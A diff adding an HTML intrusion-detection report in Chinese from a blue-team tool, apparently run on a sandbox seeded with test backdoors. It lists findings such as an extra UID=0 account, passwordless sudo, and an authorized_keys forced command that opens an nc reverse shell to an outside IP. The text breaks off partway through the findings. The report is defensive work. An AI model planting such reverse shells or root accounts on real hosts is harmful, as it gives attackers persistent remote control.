@@ -1,0 +1,1038 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>蓝队主机深度入侵检测报告</title>
+<style>
+:root{
+  --bg:#eef2f7; --card:#ffffff; --ink:#1b2735; --muted:#66788c; --line:#dfe6ee;
+  --brand:#0d3b66; --brand2:#1b5f9e;
+  --high:#c62828; --high-bg:#fdecec; --high-line:#f2b3b3;
+  --med:#b85c00; --med-bg:#fff4e2; --med-line:#f4cf94;
+  --low:#1565c0; --low-bg:#e9f2fd; --low-line:#b3d0f2;
+  --info:#546e7a; --info-bg:#eef2f5; --info-line:#cfd8dc;
+}
+*{box-sizing:border-box}
+html,body{margin:0;padding:0}
+body{background:var(--bg);color:var(--ink);font-family:"Microsoft YaHei","PingFang SC","Noto Sans CJK SC","Source Han Sans SC",-apple-system,"Segoe UI",Roboto,"Helvetica Neue",Arial,sans-serif;font-size:14px;line-height:1.65}
+.wrap{max-width:1140px;margin:0 auto;padding:0 22px}
+.topbar{background:linear-gradient(135deg,#08233f 0%,#0f3b66 55%,#1a5b99 100%);color:#fff;padding:34px 0 30px;position:relative;overflow:hidden}
+.topbar:after{content:"";position:absolute;right:-120px;top:-120px;width:360px;height:360px;border-radius:50%;background:rgba(255,255,255,.06)}
+.brand{font-size:12px;letter-spacing:2.5px;opacity:.82;text-transform:uppercase}
+.topbar h1{margin:10px 0 4px;font-size:28px;font-weight:700;letter-spacing:1px}
+.topbar .sub{font-size:12px;opacity:.68;letter-spacing:.6px}
+.topbar .tag{display:inline-block;margin-left:10px;padding:1px 10px;border:1px solid rgba(255,255,255,.45);border-radius:999px;font-size:11px;vertical-align:middle;letter-spacing:1px}
+main{padding:22px 0 40px}
+.card{background:var(--card);border:1px solid var(--line);border-radius:12px;box-shadow:0 2px 10px rgba(16,38,62,.05)}
+.meta{margin-top:0;padding:18px 22px}
+.meta-grid{display:grid;grid-template-columns:repeat(4,minmax(0,1fr));gap:12px 22px}
+.meta-item .k{display:block;font-size:12px;color:var(--muted);margin-bottom:2px}
+.meta-item .v{display:block;font-size:14px;font-weight:600;word-break:break-all}
+.meta-item.wide{grid-column:span 2}
+.verdict{margin-top:18px;border-radius:14px;padding:22px 24px;display:flex;gap:24px;align-items:stretch;flex-wrap:wrap;border:1px solid var(--line);background:var(--card)}
+.verdict.high{background:linear-gradient(135deg,#fff8f8,#fde9e9);border-color:var(--high-line)}
+.verdict.med{background:linear-gradient(135deg,#fffaf3,#ffeeda);border-color:var(--med-line)}
+.verdict.low{background:linear-gradient(135deg,#f6faff,#e4eefb);border-color:var(--low-line)}
+.verdict.safe{background:linear-gradient(135deg,#f5fbf7,#e3f3e9);border-color:#b5dcc5}
+.verdict-left{flex:1 1 420px;min-width:280px}
+.vlabel{font-size:12px;color:var(--muted);letter-spacing:1px}
+.vlevel{font-size:40px;font-weight:800;letter-spacing:2px;line-height:1.25;margin:2px 0 4px}
+.verdict.high .vlevel{color:var(--high)}
+.verdict.med .vlevel{color:var(--med)}
+.verdict.low .vlevel{color:var(--low)}
+.verdict.safe .vlevel{color:#1e7d4f}
+.vdesc{font-size:14px;color:#33475c;max-width:640px}
+.stats{display:grid;grid-template-columns:repeat(4,1fr);gap:10px;flex:1 1 380px;align-content:center}
+.stat{border-radius:10px;padding:12px 8px;text-align:center;background:rgba(255,255,255,.72);border:1px solid rgba(0,0,0,.05)}
+.stat .n{font-size:28px;font-weight:800;line-height:1.2}
+.stat .t{font-size:12px;color:var(--muted)}
+.stat.h .n{color:var(--high)} .stat.m .n{color:var(--med)} .stat.l .n{color:var(--low)} .stat.i .n{color:var(--info)}
+.notice{margin-top:14px;padding:12px 16px;border-radius:10px;font-size:13px;background:#fff8e1;border:1px solid #ffe08a;color:#6d4c00}
+.notice b{font-weight:700}
+h2.sec{font-size:19px;margin:32px 0 12px;padding-left:12px;border-left:4px solid var(--brand2);line-height:1.3}
+h2.sec .en{font-size:12px;color:var(--muted);font-weight:400;margin-left:8px;letter-spacing:.5px}
+.overview{padding:6px 0 2px;overflow-x:auto}
+.tbl{width:100%;border-collapse:collapse;font-size:13px}
+.tbl th{background:#eef3f9;color:#2c4057;text-align:left;font-weight:600;padding:9px 12px;border-bottom:1px solid var(--line);white-space:nowrap}
+.tbl td{padding:8px 12px;border-bottom:1px solid #edf1f6;vertical-align:top}
+.tbl tr:last-child td{border-bottom:none}
+.tbl tr:hover td{background:#f8fbff}
+.tbl .mono{font-family:Consolas,"SFMono-Regular",Menlo,"Courier New",monospace;font-size:12px;word-break:break-all;white-space:normal}
+.tbl a{color:var(--brand2);text-decoration:none;font-weight:600}
+.tbl a:hover{text-decoration:underline}
+.empty-ok{padding:18px 20px;color:#1e7d4f;background:#f3fbf6;border:1px solid #c6e6d2;border-radius:10px;font-size:13.5px}
+.filterbar{display:flex;flex-wrap:wrap;gap:10px;align-items:center;margin:22px 0 4px;padding:12px 16px;background:var(--card);border:1px solid var(--line);border-radius:12px}
+.filterbar .fl{font-size:12.5px;color:var(--muted);margin-right:2px}
+.fbtn{border:1px solid var(--line);background:#fff;color:#3b4f66;border-radius:999px;padding:5px 16px;font-size:13px;cursor:pointer;transition:.15s}
+.fbtn:hover{border-color:#9db7d3}
+.fbtn.active{background:var(--brand);border-color:var(--brand);color:#fff;font-weight:600}
+.fbtn[data-sev="HIGH"].active{background:var(--high);border-color:var(--high)}
+.fbtn[data-sev="MEDIUM"].active{background:var(--med);border-color:var(--med)}
+.fbtn[data-sev="LOW"].active{background:var(--low);border-color:var(--low)}
+.fbtn[data-sev="INFO"].active{background:var(--info);border-color:var(--info)}
+.filterbar input{flex:1 1 200px;min-width:180px;padding:6px 12px;border:1px solid var(--line);border-radius:999px;font-size:13px;outline:none}
+.filterbar input:focus{border-color:var(--brand2);box-shadow:0 0 0 2px rgba(27,95,158,.12)}
+.module{margin-top:20px;background:var(--card);border:1px solid var(--line);border-radius:14px;box-shadow:0 2px 10px rgba(16,38,62,.05);overflow:hidden}
+.module-head{display:flex;align-items:center;gap:12px;flex-wrap:wrap;padding:14px 18px;background:linear-gradient(90deg,#f3f7fb,#fbfdff);border-bottom:1px solid var(--line)}
+.mod-chip{display:inline-flex;align-items:center;justify-content:center;min-width:44px;height:30px;padding:0 8px;border-radius:7px;background:var(--brand);color:#fff;font-weight:700;font-size:13px;letter-spacing:1px;font-family:Consolas,monospace}
+.module-head h3{margin:0;font-size:16.5px;font-weight:700}
+.mod-sub{font-size:12px;color:var(--muted);flex:1 1 240px}
+.mod-badges{display:flex;gap:6px;flex-wrap:wrap}
+.mini{font-size:12px;padding:1px 9px;border-radius:999px;font-weight:600;white-space:nowrap}
+.mini.h{background:var(--high-bg);color:var(--high)}
+.mini.m{background:var(--med-bg);color:var(--med)}
+.mini.l{background:var(--low-bg);color:var(--low)}
+.mini.i{background:var(--info-bg);color:var(--info)}
+.mod-body{padding:4px 14px 14px}
+.finding{border:1px solid var(--line);border-left-width:4px;border-radius:10px;margin-top:12px;background:#fff;overflow:hidden}
+.finding.sev-HIGH{border-left-color:var(--high)}
+.finding.sev-MEDIUM{border-left-color:var(--med)}
+.finding.sev-LOW{border-left-color:var(--low)}
+.finding.sev-INFO{border-left-color:#90a4ae}
+.f-head{display:flex;align-items:center;gap:10px;flex-wrap:wrap;padding:10px 14px;background:#fafcfe;border-bottom:1px solid #edf1f6}
+.badge{font-size:12px;font-weight:700;padding:2px 10px;border-radius:6px;white-space:nowrap}
+.b-high{background:var(--high);color:#fff}
+.b-med{background:#e06c00;color:#fff}
+.b-low{background:var(--low);color:#fff}
+.b-info{background:#78909c;color:#fff}
+.f-id{font-family:Consolas,monospace;font-size:12.5px;color:var(--muted);font-weight:600}
+.f-title{font-size:14.5px;font-weight:700;color:#1e2f42;flex:1 1 300px}
+.f-body{padding:10px 14px 14px}
+.f-label{font-size:12px;color:var(--muted);font-weight:600;letter-spacing:.5px;margin-bottom:4px}
+.finding pre{margin:0 0 10px;padding:12px 14px;background:#0e1a29;color:#d6e2ee;border-radius:8px;font-family:Consolas,"SFMono-Regular",Menlo,"Courier New",monospace;font-size:12.5px;line-height:1.6;white-space:pre-wrap;word-break:break-all;max-height:360px;overflow:auto}
+.advice{background:#f4f8fc;border:1px solid #dbe7f3;border-radius:8px;padding:10px 14px}
+.advice .f-label{color:#1a5a96}
+.advice p{margin:0;font-size:13.5px;color:#2b3e52}
+.mod-empty{padding:16px 6px 8px;color:#1e7d4f;font-size:13.5px}
+.mod-empty-filter{padding:14px 6px 8px;color:var(--muted);font-size:13px}
+.tbl-wrap{background:var(--card);border:1px solid var(--line);border-radius:12px;overflow:hidden;box-shadow:0 2px 10px rgba(16,38,62,.05)}
+.chead{padding:14px 18px 0;font-size:13px;color:var(--muted)}
+.chip{display:inline-block;font-size:12px;padding:1px 9px;border-radius:999px;font-weight:600;white-space:nowrap}
+.chip.ok{background:#e8f6ee;color:#1e7d4f}
+.chip.skip{background:#eceff1;color:#607d8b}
+.sec-note{font-size:12.5px;color:var(--muted);margin:6px 0 10px}
+.guide{padding:18px 22px}
+.guide h4{margin:16px 0 8px;font-size:15px}
+.guide h4:first-child{margin-top:0}
+.guide ol{margin:6px 0 0;padding-left:22px}
+.guide li{margin-bottom:6px}
+.guide p{margin:6px 0}
+footer{padding:26px 0 40px;text-align:center;color:var(--muted);font-size:12px;line-height:1.9}
+@media (max-width:860px){
+  .meta-grid{grid-template-columns:repeat(2,minmax(0,1fr))}
+  .stats{grid-template-columns:repeat(4,1fr)}
+  .topbar h1{font-size:22px}
+  .vlevel{font-size:32px}
+}
+@media (max-width:520px){
+  .meta-grid{grid-template-columns:1fr}
+  .stats{grid-template-columns:repeat(2,1fr)}
+}
+@media print{
+  body{background:#fff}
+  .topbar{padding:18px 0}
+  .filterbar{display:none}
+  .card,.module,.tbl-wrap,.finding{box-shadow:none}
+  .finding{break-inside:avoid;page-break-inside:avoid}
+  .module{break-inside:auto}
+  .finding pre{max-height:none}
+}
+</style>
+</head>
+<body>
+<header class="topbar">
+  <div class="wrap">
+    <div class="brand">BLUEHUNT · 蓝队主机深度入侵检测<span class="tag">攻防演习 · 蓝队自查</span></div>
+    <h1>主机深度入侵检测报告</h1>
+    <div class="sub">Host Deep Intrusion Detection Report &nbsp;|&nbsp; 只读采集 · 自动研判 · 证据可追溯</div>
+  </div>
+</header>
+<main class="wrap">
+  <section class="card meta">
+    <div class="meta-grid">
+      <div class="meta-item"><span class="k">报告编号</span><span class="v">BH-20261216_175508-vefaas-zzu6kowr-jwmuq6t56n-dch5m8g5loq104bl9skg-sandbox</span></div>
+      <div class="meta-item"><span class="k">目标主机</span><span class="v">vefaas-zzu6kowr-jwmuq6t56n-dch5m8g5loq104bl9skg-sandbox</span></div>
+      <div class="meta-item"><span class="k">主机 IP</span><span class="v">169.254.114.234</span></div>
+      <div class="meta-item"><span class="k">执行用户</span><span class="v">root (root)</span></div>
+      <div class="meta-item wide"><span class="k">操作系统</span><span class="v">Ubuntu 22.04.5 LTS</span></div>
+      <div class="meta-item"><span class="k">内核版本</span><span class="v">6.6.95.bck.4-rc6-amd64 (x86_64)</span></div>
+      <div class="meta-item"><span class="k">运行环境</span><span class="v">否（物理机/虚拟机）</span></div>
+      <div class="meta-item"><span class="k">系统启动时间</span><span class="v">2026-12-16 17:26:34</span></div>
+      <div class="meta-item"><span class="k">排查模式</span><span class="v">standard</span></div>
+      <div class="meta-item"><span class="k">排查时间</span><span class="v">2026-12-16 17:55:08</span></div>
+      <div class="meta-item"><span class="k">排查耗时</span><span class="v">72 秒</span></div>
+      <div class="meta-item"><span class="k">工具版本</span><span class="v">BlueHunt v1.0.0</span></div>
+    </div>
+  </section>
+
+  <section class="verdict high">
+    <div class="verdict-left">
+      <div class="vlabel">综合风险等级</div>
+      <div class="vlevel">高危</div>
+      <div class="vdesc">主机存在高危风险项，高度疑似已被入侵或存在严重安全缺陷，请立即按“高危发现”逐项核实与处置。</div>
+    </div>
+    <div class="stats">
+      <div class="stat h"><div class="n">16</div><div class="t">高危</div></div>
+      <div class="stat m"><div class="n">23</div><div class="t">中危</div></div>
+      <div class="stat l"><div class="n">7</div><div class="t">低危</div></div>
+      <div class="stat i"><div class="n">5</div><div class="t">提示</div></div>
+    </div>
+  </section>
+  <div class="sec-note">共执行排查检查项 45 项（已执行 42 项，跳过 3 项），具体命令与结果见“已执行的排查命令清单”。</div>
+
+  <h2 class="sec" id="sec-overview">一、重点发现速览<span class="en">Key Findings</span></h2>
+  <div class="tbl-wrap overview"><table class="tbl">
+    <thead><tr><th style="width:92px">编号</th><th style="width:72px">等级</th><th style="width:180px">所属模块</th><th>发现项</th></tr></thead>
+    <tbody>
+      <tr><td><a href="#f-ACC-001">ACC-001</a></td><td><span class="badge b-high">高危</span></td><td>账号与认证安全</td><td><a href="#f-ACC-001" style="color:#1e2f42;text-decoration:none">发现 UID=0 的非常规特权账号</a></td></tr>
+      <tr><td><a href="#f-PRO-001">PRO-001</a></td><td><span class="badge b-high">高危</span></td><td>进程与内核</td><td><a href="#f-PRO-001" style="color:#1e2f42;text-decoration:none">进程命令行命中高危特征（反弹 Shell / 挖矿 / 下载后执行）</a></td></tr>
+      <tr><td><a href="#f-PRO-002">PRO-002</a></td><td><span class="badge b-high">高危</span></td><td>进程与内核</td><td><a href="#f-PRO-002" style="color:#1e2f42;text-decoration:none">发现运行在临时目录（/tmp、/var/tmp、/dev/shm）的可执行进程</a></td></tr>
+      <tr><td><a href="#f-NET-003">NET-003</a></td><td><span class="badge b-high">高危</span></td><td>网络连接与端口</td><td><a href="#f-NET-003" style="color:#1e2f42;text-decoration:none">解释器或网络工具进程直接监听端口</a></td></tr>
+      <tr><td><a href="#f-PER-001">PER-001</a></td><td><span class="badge b-high">高危</span></td><td>持久化与自启动</td><td><a href="#f-PER-001" style="color:#1e2f42;text-decoration:none">计划任务/定时脚本包含可疑下载执行特征</a></td></tr>
+      <tr><td><a href="#f-PER-003">PER-003</a></td><td><span class="badge b-high">高危</span></td><td>持久化与自启动</td><td><a href="#f-PER-003" style="color:#1e2f42;text-decoration:none">systemd 服务 ExecStart 包含可疑下载执行/临时目录命令</a></td></tr>
+      <tr><td><a href="#f-PER-006">PER-006</a></td><td><span class="badge b-high">高危</span></td><td>持久化与自启动</td><td><a href="#f-PER-006" style="color:#1e2f42;text-decoration:none">Shell 启动脚本包含可疑下载执行/反弹 Shell/预加载特征</a></td></tr>
+      <tr><td><a href="#f-FILE-002">FILE-002</a></td><td><span class="badge b-high">高危</span></td><td>文件系统与 Webshell</td><td><a href="#f-FILE-002" style="color:#1e2f42;text-decoration:none">临时目录发现 ELF 可执行文件（疑似恶意样本落地）</a></td></tr>
+      <tr><td><a href="#f-FILE-003">FILE-003</a></td><td><span class="badge b-high">高危</span></td><td>文件系统与 Webshell</td><td><a href="#f-FILE-003" style="color:#1e2f42;text-decoration:none">临时目录中的脚本/文件内容命中可疑命令特征</a></td></tr>
+      <tr><td><a href="#f-FILE-005">FILE-005</a></td><td><span class="badge b-high">高危</span></td><td>文件系统与 Webshell</td><td><a href="#f-FILE-005" style="color:#1e2f42;text-decoration:none">发现高危 SUID/SGID 文件（位于可写/临时目录，或为 shell/常见工具副本）</a></td></tr>
+      <tr><td><a href="#f-FILE-008">FILE-008</a></td><td><span class="badge b-high">高危</span></td><td>文件系统与 Webshell</td><td><a href="#f-FILE-008" style="color:#1e2f42;text-decoration:none">关键系统文件/目录权限过宽（组或其他用户可写）</a></td></tr>
+      <tr><td><a href="#f-FILE-012">FILE-012</a></td><td><span class="badge b-high">高危</span></td><td>文件系统与 Webshell</td><td><a href="#f-FILE-012" style="color:#1e2f42;text-decoration:none">Webshell 高危特征命中（4 个文件，最多展示 30 个）</a></td></tr>
+      <tr><td><a href="#f-RTK-001">RTK-001</a></td><td><span class="badge b-high">高危</span></td><td>Rootkit 与后门痕迹</td><td><a href="#f-RTK-001" style="color:#1e2f42;text-decoration:none">存在 /etc/ld.so.preload 动态库预加载文件（用户态 Rootkit 常见手法）</a></td></tr>
+      <tr><td><a href="#f-RTK-002">RTK-002</a></td><td><span class="badge b-high">高危</span></td><td>Rootkit 与后门痕迹</td><td><a href="#f-RTK-002" style="color:#1e2f42;text-decoration:none">/dev 目录发现 ELF 可执行文件（疑似隐藏的恶意样本）</a></td></tr>
+      <tr><td><a href="#f-LOG-002">LOG-002</a></td><td><span class="badge b-high">高危</span></td><td>日志与命令历史</td><td><a href="#f-LOG-002" style="color:#1e2f42;text-decoration:none">SSH 存在“多次登录失败后成功登录”的疑似爆破成功记录</a></td></tr>
+      <tr><td><a href="#f-LOG-008">LOG-008</a></td><td><span class="badge b-high">高危</span></td><td>日志与命令历史</td><td><a href="#f-LOG-008" style="color:#1e2f42;text-decoration:none">命令历史命中可疑特征：痕迹清理</a></td></tr>
+      <tr><td><a href="#f-ACC-003">ACC-003</a></td><td><span class="badge b-med">中危</span></td><td>账号与认证安全</td><td><a href="#f-ACC-003" style="color:#1e2f42;text-decoration:none">账号文件在近 7 天内被修改</a></td></tr>
+      <tr><td><a href="#f-ACC-004">ACC-004</a></td><td><span class="badge b-med">中危</span></td><td>账号与认证安全</td><td><a href="#f-ACC-004" style="color:#1e2f42;text-decoration:none">发现 sudo 免密（NOPASSWD）配置</a></td></tr>
+      <tr><td><a href="#f-ACC-005">ACC-005</a></td><td><span class="badge b-med">中危</span></td><td>账号与认证安全</td><td><a href="#f-ACC-005" style="color:#1e2f42;text-decoration:none">sudoers 配置文件在近 7 天内被修改</a></td></tr>
+      <tr><td><a href="#f-ACC-007">ACC-007</a></td><td><span class="badge b-med">中危</span></td><td>账号与认证安全</td><td><a href="#f-ACC-007" style="color:#1e2f42;text-decoration:none">SSH 授权公钥文件在近 7 天内被修改</a></td></tr>
+      <tr><td><a href="#f-ACC-008">ACC-008</a></td><td><span class="badge b-med">中危</span></td><td>账号与认证安全</td><td><a href="#f-ACC-008" style="color:#1e2f42;text-decoration:none">authorized_keys 中存在强制命令（command=）选项</a></td></tr>
+      <tr><td><a href="#f-ACC-009">ACC-009</a></td><td><span class="badge b-med">中危</span></td><td>账号与认证安全</td><td><a href="#f-ACC-009" style="color:#1e2f42;text-decoration:none">发现主机信任关系配置文件（.rhosts / hosts.equiv）</a></td></tr>
+      <tr><td><a href="#f-NET-002">NET-002</a></td><td><span class="badge b-med">中危</span></td><td>网络连接与端口</td><td><a href="#f-NET-002" style="color:#1e2f42;text-decoration:none">监听端口命中常见后门/远控端口</a></td></tr>
+      <tr><td><a href="#f-PER-002">PER-002</a></td><td><span class="badge b-med">中危</span></td><td>持久化与自启动</td><td><a href="#f-PER-002" style="color:#1e2f42;text-decoration:none">计划任务文件在近 7 天内被修改</a></td></tr>
+      <tr><td><a href="#f-PER-004">PER-004</a></td><td><span class="badge b-med">中危</span></td><td>持久化与自启动</td><td><a href="#f-PER-004" style="color:#1e2f42;text-decoration:none">systemd 服务 ExecStart 指向非标准路径（/root、/home、/var/www 等）</a></td></tr>
+      <tr><td><a href="#f-PER-005">PER-005</a></td><td><span class="badge b-med">中危</span></td><td>持久化与自启动</td><td><a href="#f-PER-005" style="color:#1e2f42;text-decoration:none">systemd 单元文件在近 7 天内被修改</a></td></tr>
+      <tr><td><a href="#f-PER-007">PER-007</a></td><td><span class="badge b-med">中危</span></td><td>持久化与自启动</td><td><a href="#f-PER-007" style="color:#1e2f42;text-decoration:none">Shell 启动脚本存在命令别名篡改或历史记录禁用痕迹</a></td></tr>
+      <tr><td><a href="#f-PER-008">PER-008</a></td><td><span class="badge b-med">中危</span></td><td>持久化与自启动</td><td><a href="#f-PER-008" style="color:#1e2f42;text-decoration:none">Shell 启动脚本在近 7 天内被修改</a></td></tr>
+      <tr><td><a href="#f-FILE-004">FILE-004</a></td><td><span class="badge b-med">中危</span></td><td>文件系统与 Webshell</td><td><a href="#f-FILE-004" style="color:#1e2f42;text-decoration:none">临时目录存在具有可执行权限的文件</a></td></tr>
+      <tr><td><a href="#f-FILE-006">FILE-006</a></td><td><span class="badge b-med">中危</span></td><td>文件系统与 Webshell</td><td><a href="#f-FILE-006" style="color:#1e2f42;text-decoration:none">SUID/SGID 文件在近 7 天内被修改</a></td></tr>
+      <tr><td><a href="#f-FILE-009">FILE-009</a></td><td><span class="badge b-med">中危</span></td><td>文件系统与 Webshell</td><td><a href="#f-FILE-009" style="color:#1e2f42;text-decoration:none">Web/业务目录存在其他用户可写文件，请确认</a></td></tr>
+      <tr><td><a href="#f-FILE-011">FILE-011</a></td><td><span class="badge b-med">中危</span></td><td>文件系统与 Webshell</td><td><a href="#f-FILE-011" style="color:#1e2f42;text-decoration:none">临时目录存在隐藏文件/目录</a></td></tr>
+      <tr><td><a href="#f-FILE-013">FILE-013</a></td><td><span class="badge b-med">中危</span></td><td>文件系统与 Webshell</td><td><a href="#f-FILE-013" style="color:#1e2f42;text-decoration:none">Web 脚本包含敏感函数调用（2 个文件，需人工确认）</a></td></tr>
+      <tr><td><a href="#f-FILE-014">FILE-014</a></td><td><span class="badge b-med">中危</span></td><td>文件系统与 Webshell</td><td><a href="#f-FILE-014" style="color:#1e2f42;text-decoration:none">Web 目录存在敏感文件名的脚本文件</a></td></tr>
+      <tr><td><a href="#f-FILE-015">FILE-015</a></td><td><span class="badge b-med">中危</span></td><td>文件系统与 Webshell</td><td><a href="#f-FILE-015" style="color:#1e2f42;text-decoration:none">上传/附件类目录存在可执行脚本文件</a></td></tr>
+      <tr><td><a href="#f-LOG-004">LOG-004</a></td><td><span class="badge b-med">中危</span></td><td>日志与命令历史</td><td><a href="#f-LOG-004" style="color:#1e2f42;text-decoration:none">系统日志发现账号/用户组变更记录</a></td></tr>
+      <tr><td><a href="#f-LOG-005">LOG-005</a></td><td><span class="badge b-med">中危</span></td><td>日志与命令历史</td><td><a href="#f-LOG-005" style="color:#1e2f42;text-decoration:none">sudo 日志中发现敏感命令执行记录</a></td></tr>
+      <tr><td><a href="#f-LOG-006">LOG-006</a></td><td><span class="badge b-med">中危</span></td><td>日志与命令历史</td><td><a href="#f-LOG-006" style="color:#1e2f42;text-decoration:none">命令历史命中可疑特征：下载执行</a></td></tr>
+      <tr><td><a href="#f-LOG-007">LOG-007</a></td><td><span class="badge b-med">中危</span></td><td>日志与命令历史</td><td><a href="#f-LOG-007" style="color:#1e2f42;text-decoration:none">命令历史命中可疑特征：权限维持</a></td></tr>
+    </tbody>
+  </table></div>
+  <h2 class="sec" id="sec-findings">二、风险发现与证据详情<span class="en">Findings &amp; Evidence</span></h2>
+  <div class="filterbar">
+    <span class="fl">等级筛选</span>
+    <button class="fbtn active" data-sev="ALL" type="button">全部</button>
+    <button class="fbtn" data-sev="HIGH" type="button">高危</button>
+    <button class="fbtn" data-sev="MEDIUM" type="button">中危</button>
+    <button class="fbtn" data-sev="LOW" type="button">低危</button>
+    <button class="fbtn" data-sev="INFO" type="button">提示</button>
+    <input id="kw" type="search" placeholder="输入关键字过滤发现项（编号 / 标题 / 证据内容）">
+  </div>
+
+  <section class="module" data-mod="SYS">
+    <div class="module-head">
+      <span class="mod-chip">SYS</span>
+      <h3>系统基础信息</h3>
+      <span class="mod-sub">主机名、发行版、内核、架构、资源与虚拟化环境</span>
+      <span class="mod-badges"><span class="mini i">未发现异常</span></span>
+    </div>
+    <div class="mod-body">
+      <div class="mod-empty">本模块未发现风险项。</div>
+    </div>
+  </section>
+
+  <section class="module" data-mod="ACC">
+    <div class="module-head">
+      <span class="mod-chip">ACC</span>
+      <h3>账号与认证安全</h3>
+      <span class="mod-sub">账号口令、特权账号、sudo、PAM、SSH 公钥与登录记录</span>
+      <span class="mod-badges"><span class="mini h">高危 1</span><span class="mini m">中危 6</span><span class="mini i">提示 2</span></span>
+    </div>
+    <div class="mod-body">
+      <article class="finding sev-HIGH" id="f-ACC-001" data-sev="HIGH">
+        <div class="f-head"><span class="badge b-high">高危</span><span class="f-id">ACC-001</span><span class="f-title">发现 UID=0 的非常规特权账号</span></div>
+        <div class="f-body">
+          <div class="f-label">证据</div>
+          <pre>zzgameadmin  (UID=0, HOME=/home/zzgameadmin, SHELL=/bin/bash)</pre>
+          <div class="advice"><div class="f-label">处置建议</div><p>立即核实该账号来源；非本人/非业务所需应立即锁定（usermod -L 账号）或删除，并排查其登录记录（last、/var/log/secure）及创建时间。</p></div>
+        </div>
+      </article>
+      <article class="finding sev-MEDIUM" id="f-ACC-003" data-sev="MEDIUM">
+        <div class="f-head"><span class="badge b-med">中危</span><span class="f-id">ACC-003</span><span class="f-title">账号文件在近 7 天内被修改</span></div>
+        <div class="f-body">
+          <div class="f-label">证据</div>
+          <pre>/etc/passwd        修改时间: 2026-12-16 17:53:05/etc/shadow        修改时间: 2026-12-16 17:53:05--- 相对 /etc/passwd- 的差异 ---
+&gt; zzgameadmin:x:0:0:test:/home/zzgameadmin:/bin/bash</pre>
+          <div class="advice"><div class="f-label">处置建议</div><p>核实是否为正常的开户、改密、加组操作；若非运维操作，立即排查新增账号、提权变更及其登录记录。</p></div>
+        </div>
+      </article>
+      <article class="finding sev-MEDIUM" id="f-ACC-004" data-sev="MEDIUM">
+        <div class="f-head"><span class="badge b-med">中危</span><span class="f-id">ACC-004</span><span class="f-title">发现 sudo 免密（NOPASSWD）配置</span></div>
+        <div class="f-body">
+          <div class="f-label">证据</div>
+          <pre>/etc/sudoers.d/user:1:user ALL=(ALL) NOPASSWD:ALL
+/etc/sudoers.d/user:2:user ALL=(ALL) NOPASSWD:ALL</pre>
+          <div class="advice"><div class="f-label">处置建议</div><p>确认该免密规则是否为业务所必需；攻击者获得普通账号后可借此直接提权，建议收窄授权范围或移除 NOPASSWD。</p></div>
+        </div>
+      </article>
+      <article class="finding sev-MEDIUM" id="f-ACC-005" data-sev="MEDIUM">
+        <div class="f-head"><span class="badge b-med">中危</span><span class="f-id">ACC-005</span><span class="f-title">sudoers 配置文件在近 7 天内被修改</span></div>
+        <div class="f-body">
+          <div class="f-label">证据</div>
+          <pre>/etc/sudoers.d/user  修改时间: 2026-12-16 17:34:28</pre>
+          <div class="advice"><div class="f-label">处置建议</div><p>核实是否为授权变更；检查新增条目是否授予了异常用户或异常命令的 root 权限。</p></div>
+        </div>
+      </article>
+      <article class="finding sev-MEDIUM" id="f-ACC-007" data-sev="MEDIUM">
+        <div class="f-head"><span class="badge b-med">中危</span><span class="f-id">ACC-007</span><span class="f-title">SSH 授权公钥文件在近 7 天内被修改</span></div>
+        <div class="f-body">
+          <div class="f-label">证据</div>
+          <pre>/root/.ssh/authorized_keys  (用户=root, 修改时间=2026-12-16 17:53:05)</pre>
+          <div class="advice"><div class="f-label">处置建议</div><p>authorized_keys 被写入新公钥是攻击者常见的持久化手法；请确认是否本人操作，否则删除新增公钥并排查入侵途径。</p></div>
+        </div>
+      </article>
+      <article class="finding sev-MEDIUM" id="f-ACC-008" data-sev="MEDIUM">
+        <div class="f-head"><span class="badge b-med">中危</span><span class="f-id">ACC-008</span><span class="f-title">authorized_keys 中存在强制命令（command=）选项</span></div>
+        <div class="f-body">
+          <div class="f-label">证据</div>
+          <pre>/root/.ssh/authorized_keys: 1:command="nc -e /bin/sh 47.100.1.2 5555" ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAITestKeyOnlyForBlueHuntTest backdoor@kali</pre>
+          <div class="advice"><div class="f-label">处置建议</div><p>核实该受限公钥用途；攻击者可利用 command= 执行指定程序实现持久化。</p></div>
+        </div>
+      </article>
+      <article class="finding sev-MEDIUM" id="f-ACC-009" data-sev="MEDIUM">
+        <div class="f-head"><span class="badge b-med">中危</span><span class="f-id">ACC-009</span><span class="f-title">发现主机信任关系配置文件（.rhosts / hosts.equiv）</span></div>
+        <div class="f-body">
+          <div class="f-label">证据</div>
+          <pre>/root/.rhosts</pre>
+          <div class="advice"><div class="f-label">处置建议</div><p>此类文件允许无口令信任登录，若非历史业务必须，建议删除并检查 PAM 中 pam_rhosts 配置。</p></div>
+        </div>
+      </article>
+      <article class="finding sev-INFO" id="f-ACC-002" data-sev="INFO">
+        <div class="f-head"><span class="badge b-info">提示</span><span class="f-id">ACC-002</span><span class="f-title">可交互登录账号清单</span></div>
+        <div class="f-body">
+          <div class="f-label">说明与证据</div>
+          <pre>root             UID=0      HOME=/root
+user             UID=1234   HOME=/home/user
+zzgameadmin      UID=0      HOME=/home/zzgameadmin</pre>
+          <div class="advice"><div class="f-label">处置建议</div><p>请逐一确认上述账号均为业务或运维所需；对废弃账号及时锁定或删除，禁止多人共用账号。</p></div>
+        </div>
+      </article>
+      <article class="finding sev-INFO" id="f-ACC-006" data-sev="INFO">
+        <div class="f-head"><span class="badge b-info">提示</span><span class="f-id">ACC-006</span><span class="f-title">发现 SSH 授权公钥（共 1 个文件 / 1 条公钥）</span></div>
+        <div class="f-body">
+          <div class="f-label">说明与证据</div>
+          <pre>[/root/.ssh/authorized_keys]  用户=root  公钥数=1  修改时间=2026-12-16 17:53:05
+command="nc -e /bin/sh 47.100.1.2 5555" ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAITestKeyOnlyForBlueHuntTest backdoor@kali</pre>
+          <div class="advice"><div class="f-label">处置建议</div><p>请逐一核对公钥注释、指纹与所属人员；对非本人/非运维的公钥立即删除，并排查对应时间段的登录与操作记录。</p></div>
+        </div>
+      </article>
+      <div class="mod-empty-filter" style="display:none">当前筛选条件下本模块无匹配项。</div>
+    </div>
+  </section>
+
+  <section class="module" data-mod="PRO">
+    <div class="module-head">
+      <span class="mod-chip">PRO</span>
+      <h3>进程与内核</h3>
+      <span class="mod-sub">进程快照、可疑命令行、可执行文件/环境变量异常、内核模块</span>
+      <span class="mod-badges"><span class="mini h">高危 2</span></span>
+    </div>
